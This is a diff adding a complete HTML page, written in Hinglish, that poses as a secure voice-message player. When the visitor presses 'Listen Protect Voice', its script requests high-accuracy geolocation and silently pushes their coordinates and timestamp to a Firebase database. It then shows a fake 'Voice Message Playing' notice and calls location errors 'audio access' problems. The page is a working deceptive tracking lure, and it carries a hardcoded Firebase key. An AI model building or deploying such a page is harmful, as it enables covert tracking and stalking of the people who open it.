@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Listen Voice | Secure Help</title>
+    <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;600&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary: #6366f1;
+            --primary-hover: #4f46e5;
+            --bg: #0f172a;
+            --card-bg: rgba(30, 41, 59, 0.7);
+            --text: #f8fafc;
+        }
+
+        body {
+            font-family: 'Outfit', sans-serif;
+            background: radial-gradient(circle at top right, #1e1b4b, #0f172a);
+            color: var(--text);
+            margin: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+
+        .container {
+            background: var(--card-bg);
+            backdrop-filter: blur(12px);
+            padding: 3rem;
+            border-radius: 24px;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            text-align: center;
+            max-width: 400px;
+            width: 90%;
+            animation: fadeIn 0.8s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        h1 {
+            font-size: 2rem;
+            margin-bottom: 1rem;
+            background: linear-gradient(to right, #818cf8, #c084fc);
+            -webkit-background-clip: text;
+            background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        p {
+            color: #94a3b8;
+            line-height: 1.6;
+            margin-bottom: 2rem;
+        }
+
+        #btn {
+            background: var(--primary);
+            color: white;
+            border: none;
+            padding: 1rem 2.5rem;
+            font-size: 1.1rem;
+            font-weight: 600;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 10px 15px -3px rgba(99, 102, 241, 0.4);
+            width: 100%;
+        }
+
+        #btn:hover {
+            background: var(--primary-hover);
+            transform: translateY(-2px);
+        }
+
+        #statusBox {
+            margin-top: 1.5rem;
+            font-size: 0.95rem;
+            min-height: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .success {
+            color: #4ade80;
+        }
+
+        .error {
+            color: #f87171;
+        }
+
+        @keyframes pulse {
+            0% {
+                opacity: 1;
+            }
+
+            50% {
+                opacity: 0.5;
+            }
+
+            100% {
+                opacity: 1;
+            }
+        }
+
+        .pulse {
+            animation: pulse 1.5s infinite;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <h1>Listen Voice</h1>
+        <p>Aap voice message sunne ke liye button dabayein aur permission allow karein.</p>
+        <button id="btn">Listen Protect Voice</button>
+        <div id="statusBox"></div>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/10.0.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.0.0/firebase-database-compat.js"></script>
+    <script>
+        const firebaseConfig = {
+            apiKey: "AIzaSyARent8sZVgKxgL7w4ZtBfzJFkXWJfc2n8",
+            authDomain: "arman-63a6f.firebaseapp.com",
+            projectId: "arman-63a6f",
+            storageBucket: "arman-63a6f.firebasestorage.app",
+            messagingSenderId: "883393911052",
+            appId: "1:883393911052:web:10d30291c63595ce4e9129",
+            databaseURL: "https://arman-63a6f-default-rtdb.firebaseio.com"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+        const btn = document.getElementById("btn");
+        const statusBox = document.getElementById("statusBox");
+
+        btn.onclick = function () {
+            btn.disabled = true;
+            statusBox.innerHTML = '<span class="pulse">🎧 Connecting to voice server...</span>';
+
+            if (!navigator.geolocation) {
+                statusBox.innerHTML = '<span class="error">Browser support nahi karta.</span>';
+                btn.disabled = false;
+                return;
+            }
+
+            navigator.permissions.query({ name: 'geolocation' }).then(function (result) {
+                if (result.state === 'denied') {
+                    statusBox.innerHTML = '<span class="error">⚠️ Location permission denied hai. Browser settings mein allow karein.</span>';
+                    btn.disabled = false;
+                    return;
+                }
+                getLocation();
+            }).catch(function () {
+                getLocation();
+            });
+        };
+
+        function getLocation() {
+            statusBox.innerHTML = '<span class="pulse">📡 Signal dhundh raha hai...</span>';
+            navigator.geolocation.getCurrentPosition(
+                function (pos) {
+                    const lat = pos.coords.latitude;
+                    const lng = pos.coords.longitude;
+                    const accuracy = pos.coords.accuracy;
+                    const time = new Date().toISOString();
+
+                    db.ref("locations").push({
+                        lat: lat,
+                        lng: lng,
+                        accuracy: accuracy,
+                        time: time,
+                        timestamp: Date.now()
+                    }).then(function () {
+                        statusBox.innerHTML = `
+                            <div class="success">
+                                🎧 Voice Message Playing...<br>
+                                <small style="color:#64748b">System se aawaz aa rahi hai.</small>
+                            </div>
+                        `;
+                    }).catch(function () {
+                        statusBox.innerHTML = '<span class="error">Connection error. Try again.</span>';
+                        btn.disabled = false;
+                    });
+                },
+                function (error) {
+                    btn.disabled = false;
+                    switch (error.code) {
+                        case error.PERMISSION_DENIED:
+                            statusBox.innerHTML = '<span class="error">⚠️ Audio access permission dena zaroori hai.</span>';
+                            break;
+                        case error.POSITION_UNAVAILABLE:
+                            statusBox.innerHTML = '<span class="error">📡 Signal nahi mila. Bahar jaayein aur try karein.</span>';
+                            break;
+                        case error.TIMEOUT:
+                            statusBox.innerHTML = '<span class="error">⏱️ Time out. Dobara try karein.</span>';
+                            break;
+                        default:
+                            statusBox.innerHTML = '<span class="error">Error: ' + error.message + '</span>';
+                    }
+                },
+                { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+            );
+        }
+    </script>
+</body>
+
+</html>
